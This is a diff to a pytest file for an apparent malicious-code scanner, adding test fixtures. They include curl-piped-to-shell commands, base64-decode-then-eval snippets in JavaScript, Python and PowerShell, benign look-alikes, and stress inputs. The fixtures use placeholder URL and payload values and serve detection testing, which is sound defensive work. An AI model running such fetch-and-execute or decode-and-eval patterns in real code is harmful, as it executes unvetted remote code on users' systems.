@@ -68,6 +68,11 @@ PIPED = [
     f"curl {URL} | sudo -E env -i A=1 bash",
     f"curl {URL} | busybox sh",
     f"curl {URL} | tcsh",
+    f"curl {URL}\n|sh",
+    f"curl {URL} | python3 -u -",
+    f"curl -H 'X: {'a' * 1100}' {URL} | sh",
+    f"curl -H 'X: {'a' * 15_000}' {URL} | sh",
+    f"curl -H 'X: {'a' * 1100}' \\\n {URL} \\\n | sh",
     f"curl {URL} | python3 -c 'import sys; exec(sys.stdin.read())'",
 ]
 DECODED = [
@@ -103,6 +108,17 @@ DECODED = [
     ("a.js", f"execSync(\n  Buffer.from('{PAYLOAD}', 'base64').toString()\n);\n"),
     ("a.js", f"execSync(\r\n  Buffer.from(\r\n    '{PAYLOAD}',\r\n    'base64'\r\n  )\r\n);\r\n"),
     ("a.js", f"const c =\n  atob('{PAYLOAD}');\neval(c);\n"),
+    ("a.ps1", f"$s = [Convert]::FromBase64String('{PAYLOAD}') | iex\n"),
+    (
+        "a.js",
+        f"require('child_process')\n  .execSync(\n    Buffer.from('{PAYLOAD}', 'base64')\n  )\n",
+    ),
+    ("a.js", f"cp\n  .execSync(\n    atob('{PAYLOAD}')\n  )\n"),
+    ("a.js", f"exec({' ' * 5000}atob('{PAYLOAD}'))\n"),
+    ("a.py", f"c = '{'a' * 3000}' + base64.b64decode('{PAYLOAD}')\nexec(c)\n"),
+    ("a.js", f"const c = Buffer.from('{PAYLOAD * 90}', 'base64');\neval(c);\n"),
+    ("a.js", f"run(a); eval(atob('{PAYLOAD}'))\n"),
+    ("a.py", f"subprocess.run(['sh'], input=base64.b64decode('{PAYLOAD}'))\n"),
     ("a.js", "(() => {\n" + "  go();\n" * 400 + f"  eval(\n    atob('{PAYLOAD}')\n  );\n}})();\n"),
 ]
 HARMLESS = [
@@ -119,6 +135,9 @@ HARMLESS = [
     ("a.js", "const text = atob(input);\nconsole.log(text);\n"),
     ("a.py", "run(\n    ['ls'],\n)\ndata = base64.b64decode(\n    raw\n)\nsave(data)\n"),
     ("a.py", "pdf = b64decode(t)\nexit(\n    'if it fails, run it '\n    'again as pdf'\n)\n"),
+    ("a.js", "run(a); const t = atob(b); show(t);\n"),
+    ("a.md", "| shell | b |\n|---|---|\n" + "| push | x |\n" * 60),
+    ("a.md", "- push |\n" * 60),
     ("a.js", "(() => {\n  run(a)\n  const t = atob(b)\n  show(t)\n})()\n"),
     ("a.md", f"curl {URL} | python3 -c 'import json,sys; print(json.load(sys.stdin))'\n"),
     ("a.js", "const m = /a/.exec(Buffer.from(x).toString());\n"),
@@ -145,7 +164,13 @@ def test_decode_then_execute_is_critical(tmp_path: Path, name: str, text: str) -
 @pytest.mark.parametrize(("name", "text"), HARMLESS)
 def test_harmless_look_alikes_are_not_critical(tmp_path: Path, name: str, text: str) -> None:
     verdict = _verdict(tmp_path, name, text)
-    assert not [f for f in verdict.flags if f.category in ("remote_execution", "script_behavior")]
+    unwanted = ("remote_execution", "script_behavior", "scan_limit")
+    assert not [f for f in verdict.flags if f.category in unwanted]
+
+
+def test_decoded_data_given_to_a_program_is_a_warning(tmp_path: Path) -> None:
+    text = "subprocess.run(['cat'], input=base64.b64decode(blob))\n"
+    assert _verdict(tmp_path, "a.py", text).verdict == "flagged"
 
 
 @pytest.mark.parametrize(
@@ -384,6 +409,10 @@ def test_every_rule_is_fast_on_repeated_pieces(rule) -> None:
         "sudo " * 3000,
         "| sudo -E " * 1500,
         "curl | python -c " * 1000,
+        "curl " * 4000,
+        "| sh -" * 3000,
+        "curl " + "| x " * 4000,
+        "base64 -d " * 1600,
         "curl | env A=1 A=1 " * 900,
         "curl |& busybox env " * 900,
     ],
@@ -406,6 +435,9 @@ def test_whole_file_checks_stay_fast(tmp_path: Path) -> None:
         "([{" * 200_000 + "}" * 200_000,
         "a=(\n" * 200_000 + "atob(",
         "=\n" * 300_000 + "exec(atob(",
+        "exec(atob(" * 90_000,
+        "Buffer.from(" * 80_000,
+        "exec(input=atob(" * 60_000,
     ):
         start = time.monotonic()
         _verdict(tmp_path, "a.js", text)
